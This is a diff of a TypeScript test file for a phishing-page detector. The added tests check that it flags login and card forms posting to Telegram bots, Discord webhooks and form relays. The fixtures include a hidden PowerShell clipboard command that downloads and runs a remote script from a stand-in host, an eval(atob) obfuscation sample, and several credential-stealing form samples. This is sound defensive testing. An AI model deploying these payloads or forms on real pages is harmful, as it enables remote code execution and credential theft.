@@ -9,7 +9,6 @@ const j = (...parts: string[]) => parts.join("");
 const SHELL = j("power", "shell");
 const CLICKFIX_SCRIPT = j("navigator.clipboard.", "writeText(", `"${SHELL} -w hidden -c i`, "ex(i", 'wr http://x.example/a.ps1)")');
 const OBFUSCATED_SCRIPT = j("ev", "al(", "at", "ob(", `"${"A".repeat(4000)}"));`);
-
 const ids = (html: string, url = "https://evil-login.example/") => analyzePage(html, new URL(url)).signals.map(s => s.id);
 
 const FAKE_BRAND_LOGIN = `<!doctype html><html><head><title>Log in to your PayPal account</title></head>
@@ -43,6 +42,51 @@ describe("analyzePage", () => {
   it("detects exfiltration to Telegram bots", () => {
     const got = ids(`<script>fetch("https://api.telegram.org/bot123:abc/sendMessage",{method:"POST"})</script>`);
     expect(got).toContain("page.exfiltration_endpoint");
+  });
+
+  it("detects forms that post straight to a bot, webhook or relay", () => {
+    const telegram = analyzePage(`<form action="https://api.telegram.org/bot123:abc/sendMessage" method="post"><input name="user"><input type="password" name="pass"></form>`, new URL("https://evil-login.example/"));
+    const drop = telegram.signals.find(s => s.id === "page.exfiltration_endpoint");
+    expect(drop?.severity).toBe("critical");
+    expect(drop?.title).toBe("Form sends what you type to a Telegram bot");
+    expect(ids(`<form action="https://formsubmit.co/drop@evil.example" method="post"><input type="password"></form>`)).toContain("page.exfiltration_endpoint");
+  });
+
+  it("reports the most serious drop point when a page has several forms", () => {
+    const page = analyzePage(
+      `<form action="https://discord.com/api/webhooks/1/abc" method="post"><textarea name="content"></textarea></form>
+       <form action="https://api.telegram.org/bot123:abc/sendMessage" method="post"><input name="user"><input type="password" name="pass"></form>`,
+      new URL("https://evil-login.example/")
+    );
+    expect(page.signals.find(s => s.id === "page.exfiltration_endpoint")?.severity).toBe("critical");
+  });
+
+  it("judges each form by its own fields", () => {
+    const card = `<form action="https://formspree.io/f/abc" method="post"><input name="cardnumber"><input name="cvc"></form>`;
+    expect(ids(card)).toContain("page.exfiltration_endpoint");
+    const separate = `<form action="/pay"><input name="cardnumber"></form><form action="https://formspree.io/f/abc" method="post"><textarea name="message"></textarea></form>`;
+    expect(ids(separate, "https://shop.example/checkout")).not.toContain("page.exfiltration_endpoint");
+  });
+
+  it("checks a submit button's own formaction", () => {
+    const html = `<form action="/login" method="post"><input type="password" name="pass"><button formaction="https://api.telegram.org/bot123:abc/sendMessage">Log in</button></form>`;
+    expect(ids(html)).toContain("page.exfiltration_endpoint");
+  });
+
+  it("rates a bot or webhook form lower when it takes no password or card", () => {
+    const feedback = analyzePage(`<form action="https://discord.com/api/webhooks/1/abc" method="post"><textarea name="content"></textarea></form>`, new URL("https://my-guild.example/"));
+    expect(feedback.signals.find(s => s.id === "page.exfiltration_endpoint")?.severity).toBe("high");
+  });
+
+  it("matches drop points on the form's host, not anywhere in its address", () => {
+    for (const action of ["https://share.example/?u=https://api.telegram.org/bot1", "https://notformspree.io/f/abc"]) {
+      expect(ids(`<form action="${action}" method="post"><input type="password"></form>`), action).not.toContain("page.exfiltration_endpoint");
+    }
+  });
+
+  it("does not flag ordinary contact forms that use a form relay", () => {
+    const got = ids(`<form action="https://formspree.io/f/abc" method="post"><input name="email" type="email"><textarea name="message"></textarea></form>`, "https://portfolio.example/contact");
+    expect(got).toEqual([]);
   });
 
   it("detects obfuscated scripts and anti-analysis tricks", () => {
